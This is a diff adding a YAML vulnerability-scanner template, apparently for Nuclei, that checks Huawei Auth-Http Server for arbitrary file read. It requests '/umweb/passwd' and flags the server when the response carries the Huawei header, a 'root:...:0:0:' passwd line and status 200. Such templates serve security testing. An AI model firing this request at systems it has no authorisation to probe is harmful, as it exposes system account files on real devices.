@@ -1,0 +1,28 @@
+id: huawei-authhttp-lfi
+info:
+  name: Huawei Auth Http Server - Arbitrary File Read
+  severity: high
+  tags:
+  - lfi
+  - huawei
+  - authhttp
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/umweb/passwd'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: header
+    condition: or
+    words:
+    - Huawei Auth-Http Server
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+  - type: status
+    status:
+    - 200
